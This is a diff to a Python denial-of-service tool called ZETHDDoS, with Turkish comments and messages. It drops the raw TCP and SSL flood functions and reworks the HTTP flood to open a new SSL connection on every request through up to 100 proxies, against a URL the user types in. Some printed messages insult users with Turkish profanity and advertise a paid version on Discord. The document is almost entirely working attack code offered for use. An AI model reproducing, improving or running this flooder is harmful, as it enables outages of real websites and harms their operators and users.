@@ -11,7 +11,7 @@ import urllib3
 # Loglama ayarı
 logging.basicConfig(level=logging.INFO, format='%(asctime)s - %(message)s')
 
-class ZETHDDoSElite:
+class ZETHDDoSEliteFixed:
     def __init__(self, target_url, proxies_file="proxies.txt", duration=60, num_proxies=5):
         self.target_url = target_url
         self.proxies_file = proxies_file
@@ -45,13 +45,16 @@ class ZETHDDoSElite:
                 self.proxy_list.extend(self.proxy_list)
             self.proxy_list = self.proxy_list[:self.num_proxies]
             
-            print(f"✅ {len(self.proxy_list)} proxy yüklendi ZethDDoS Başlatılıyor.")
+            print(f" {len(self.proxy_list)} proxy yüklendi.")
         except FileNotFoundError:
-            print("⚠️ Uyarı: proxies.txt bulunamadı. Direkt modda çalışacak Dcde Gelip Ağlarsan Çalışmıyo diye ananı sikerim.")
+            print("⚠ Uyarı: proxies.txt bulunamadı. Direkt modda çalışacak Hatalı Çalışırsa Dcde ağlama ananı sikerim.")
             self.proxy_list = [""] * self.num_proxies
 
-    async def http_flood(self, session, proxy=None):
-        """HTTP Flood: Yüksek hacimli HTTP istekleri."""
+    async def http_flood_with_ssl(self, session, proxy=None):
+        """
+        SSL ile birlikte HTTP Flood.
+        Her istekte yeni bir SSL bağlantısı kurulur, bu da sunucunun SSL işleme kapasitesini zorlar.
+        """
         headers = {
             "User-Agent": self.ua.random,
             "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
@@ -71,132 +74,74 @@ class ZETHDDoSElite:
         proxy_url = f"http://{proxy}" if proxy else None
         
         try:
-            # Çok kısa timeout, sunucuyu bekletmeden yeni istek at
-            async with session.get(self.target_url, headers=headers, proxy=proxy_url, timeout=aiohttp.ClientTimeout(total=2)) as response:
-                pass
+            # Yeni bir connector oluşturarak her seferinde yeni bir bağlantı kurmayı sağla
+            # Bu, sunucunun bağlantı havuzunu doldurur
+            connector = aiohttp.TCPConnector(limit=1, limit_per_host=1, force_close=True)
+            
+            async with aiohttp.ClientSession(connector=connector) as local_session:
+                # timeout'u kısa tut, böylece sunucu beklemek zorunda kalmaz ve yeni isteklere geçer
+                async with local_session.get(self.target_url, headers=headers, proxy=proxy_url, timeout=aiohttp.ClientTimeout(total=5)) as response:
+                    pass
         except Exception:
             pass
 
-    async def tcp_flood(self, proxy=None):
-        """TCP Flood: Doğrudan TCP paketleri ile sunucunun yığınını doldurur."""
-        # Socket oluştur
-        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    async def run_proxy_worker(self, proxy, worker_id):
+        """
+        Her proxy için ayrı bir worker fonksiyonu.
+        Belirli bir süre boyunca 0.1 saniye aralıklarla istek atar.
+        """
+        print(f"ZethDDoS {worker_id + 1} (Proxy: {proxy}) başlatıldı.")
         
-        # Proxy varsa SOCKS5 veya HTTP proxy kullanımı burada daha karmaşıktır, 
-        # basitlik için direkt TCP connection yapacağız (proxy olmadan) 
-        # veya proxy IP'sine bağlanacağız.
-        # Not: Python'da doğrudan SOCKS5 proxy ile raw socket çok zordur.
-        # Bu yüzden bu modda proxy IP'sine direkt bağlanıyoruz.
+        start_time = time.time()
+        request_count = 0
         
-        try:
-            if proxy:
-                ip, port = proxy.split(":")
-                port = int(port)
-                sock.connect((ip, port))
-            else:
-                sock.connect((self.host, self.port))
+        while True:
+            elapsed = time.time() - start_time
+            if elapsed >= self.duration:
+                break
             
-            # Sürekli veri gönder (Sunucuyu meşgul et)
-            while True:
-                data = f"GET / HTTP/1.1\r\nHost: {self.host}\r\nUser-Agent: {self.ua.random}\r\n\r\n".encode('utf-8')
-                sock.send(data)
-                # Küçük bir uyku, CPU'yu tamamen yakmadan devam et
-                await asyncio.sleep(0.01)
-                
-        except Exception:
-            pass
-        finally:
             try:
-                sock.close()
-            except:
-                pass
-
-    async def ssl_flood(self, proxy=None):
-        """SSL Flood: SSL El Sıkışmasını zorlayarak CPU'yu tüketir."""
-        context = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
-        context.check_hostname = False
-        context.verify_mode = ssl.CERT_NONE
-        
-        try:
-            if proxy:
-                # Basit HTTP proxy üzerinden SSL handshake
-                # Not: Bu kısım proxy türüne göre değişir, burada varsayılan HTTP proxy kullanılıyor.
-                # Daha gelişmiş bir SOCKS5 proxy desteği için 'socks' kütüphanesi gerekebilir.
+                await self.http_flood_with_ssl(None, proxy)
+                request_count += 1
+            except Exception as e:
                 pass
             
-            # Direkt hedefe SSL bağlantısı dene
-            loop = asyncio.get_event_loop()
-            reader, writer = await asyncio.open_connection(self.host, self.port, ssl=context)
-            
-            # Sürekli SSL handshake yap
-            while True:
-                # Veri gönder
-                data = b"GET / HTTP/1.1\r\nHost: " + self.host.encode() + b"\r\n\r\n"
-                writer.write(data)
-                await writer.drain()
-                await asyncio.sleep(0.01)
-                
-        except Exception:
-            pass
-        finally:
-            try:
-                writer.close()
-            except:
-                pass
-
-    async def run_proxy_task(self, proxy, index):
-        """Her proxy için ayrı bir görev başlat."""
-        print(f" ZethDDoS {index+1} ({proxy}) Proxysi İle  başlatıldı...")
+            # 0.1 saniye bekle
+            await asyncio.sleep(0.1)
         
-        # Connector oluştur (Event loop içinde)
-        connector = aiohttp.TCPConnector(limit=0, limit_per_host=0, force_close=False)
+        end_time = time.time()
+        total_time = end_time - start_time
+        rps = request_count / total_time if total_time > 0 else 0
         
-        async with aiohttp.ClientSession(connector=connector) as session:
-            start_time = time.time()
-            while True:
-                elapsed = time.time() - start_time
-                if elapsed >= self.duration:
-                    break
-                
-                # Her proxy aynı anda 3 farklı saldırı türü yapar
-                # 1. HTTP Flood
-                await self.http_flood(session, proxy)
-                
-                # 2. TCP Flood (Ayrı bir socket ile)
-                await self.tcp_flood(proxy)
-                
-                # 3. SSL Flood (Ayrı bir socket ile)
-                await self.ssl_flood(proxy)
-                
-                # Çok kısa bekle, hızı artırmak için
-                await asyncio.sleep(0.001)
+        print(f" ZethDDoS {worker_id + 1} ({proxy}) durdu. Toplam İstek: {request_count}, RPS: {rps:.2f}")
 
     async def attack(self):
         """Ana saldırı yöneticisi."""
         print("="*50)
-        print("   ZETHDDoS")
+        print("   ZETHDDoS Free User -")
         print("="*50)
-        print(f"🎯 Hedef: {self.target_url}")
-        print(f"🌐 Proxy Sayısı: {len(self.proxy_list)}")
-        print(f"⏱️ Süre: {self.duration} saniye")
-        print(f"⚡ Mod:Ücretsiz DDoS Modu Paralı Olanı İçin Dc:zethcxn")
+        print(f" Hedef: {self.target_url}")
+        print(f" Proxy Sayısı: {len(self.proxy_list)}")
+        print(f"⏱ Süre: {self.duration} saniye")
+        print(f"⏱ İstek Aralığı: 0.1 saniye")
+        print(f" Mod: Ücretsiz Kullanıcı Modu")
         print("-" * 50)
         
         # Tüm proxyleri eş zamanlı başlat
         tasks = []
         for i, proxy in enumerate(self.proxy_list):
-            tasks.append(asyncio.create_task(self.run_proxy_task(proxy, i)))
+            tasks.append(asyncio.create_task(self.run_proxy_worker(proxy, i)))
         
         # Tüm görevleri tamamla
         await asyncio.gather(*tasks)
         
         print("\n" + "="*50)
-        print("🏁 Saldırı Tamamlandı!, Site Çöktü Yada Yavaşladı.")
+        print(" Saldırı Tamamlandı!")
         print("="*50)
 
 def main():
     print("="*50)
-    print("   ZETHDDoS Kurulumu")
+    print("   ZETHDDoS")
     print("="*50)
     
     target = input("Hedef URL girin (örn: https://example.com): ").strip()
@@ -208,7 +153,7 @@ def main():
     except ValueError:
         duration = 60
         
-    ddos = ZETHDDoSElite(target, duration=duration, num_proxies=5)
+    ddos = ZETHDDoSEliteFixed(target, duration=duration, num_proxies=100)
     asyncio.run(ddos.attack())
 
 if __name__ == "__main__":
